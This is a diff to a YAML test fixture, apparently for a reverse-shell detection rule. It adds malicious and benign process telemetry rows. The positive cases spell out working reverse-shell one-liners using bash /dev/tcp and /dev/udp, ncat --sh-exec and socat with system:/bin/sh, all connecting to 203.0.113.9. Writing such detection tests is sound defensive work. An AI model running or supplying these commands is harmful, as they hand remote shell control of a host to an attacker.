@@ -15,6 +15,45 @@ positive_cases:
         ReportId: 4001
         FileName: bash
         ProcessCommandLine: bash -c "bash -i >& /dev/tcp/203.0.113.9/443 0>&1"
+  - name: UDP dev reverse shell
+    rows:
+      - Timestamp: '2026-12-01T03:05:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: app-au-01.example.local
+        AccountName: www-data
+        InitiatingProcessAccountName: www-data
+        InitiatingProcessFileName: nginx
+        InitiatingProcessCommandLine: nginx
+        FolderPath: /bin/bash
+        ReportId: 4002
+        FileName: bash
+        ProcessCommandLine: bash -c "sh -i >& /dev/udp/203.0.113.9/53 0>&1"
+  - name: Ncat sh-exec reverse shell
+    rows:
+      - Timestamp: '2026-12-01T03:10:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: app-au-01.example.local
+        AccountName: www-data
+        InitiatingProcessAccountName: www-data
+        InitiatingProcessFileName: sh
+        InitiatingProcessCommandLine: sh
+        FolderPath: /usr/bin/ncat
+        ReportId: 4003
+        FileName: ncat
+        ProcessCommandLine: ncat --sh-exec /bin/bash 203.0.113.9 443
+  - name: Socat system reverse shell
+    rows:
+      - Timestamp: '2026-12-01T03:15:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: app-au-01.example.local
+        AccountName: www-data
+        InitiatingProcessAccountName: www-data
+        InitiatingProcessFileName: sh
+        InitiatingProcessCommandLine: sh
+        FolderPath: /usr/bin/socat
+        ReportId: 4004
+        FileName: socat
+        ProcessCommandLine: socat tcp-connect:203.0.113.9:443 system:/bin/sh,pty,stderr
 negative_cases:
   - name: Port check with netcat
     rows:
@@ -30,3 +69,42 @@ negative_cases:
         ReportId: 4001
         FileName: nc
         ProcessCommandLine: nc -zv 192.0.2.10 443
+  - name: Netcat port check against hyphenated hostname containing -e
+    rows:
+      - Timestamp: '2026-12-01T03:20:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: app-au-01.example.local
+        AccountName: ops
+        InitiatingProcessAccountName: ops
+        InitiatingProcessFileName: bash
+        InitiatingProcessCommandLine: bash
+        FolderPath: /usr/bin/nc
+        ReportId: 4005
+        FileName: nc
+        ProcessCommandLine: nc -zv web-e.corp.internal 443
+  - name: Netcat port check against hyphenated hostname containing -c
+    rows:
+      - Timestamp: '2026-12-01T03:25:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: app-au-01.example.local
+        AccountName: ops
+        InitiatingProcessAccountName: ops
+        InitiatingProcessFileName: bash
+        InitiatingProcessCommandLine: bash
+        FolderPath: /usr/bin/nc
+        ReportId: 4006
+        FileName: nc
+        ProcessCommandLine: nc -zv db-c.corp.internal 5432
+  - name: Benign socat TCP port forward
+    rows:
+      - Timestamp: '2026-12-01T03:30:00Z'
+        DeviceId: 00000000-0000-0000-0000-0000000000d1
+        DeviceName: app-au-01.example.local
+        AccountName: ops
+        InitiatingProcessAccountName: ops
+        InitiatingProcessFileName: systemd
+        InitiatingProcessCommandLine: systemd
+        FolderPath: /usr/bin/socat
+        ReportId: 4007
+        FileName: socat
+        ProcessCommandLine: socat -d -d tcp-listen:8080,fork tcp:127.0.0.1:80
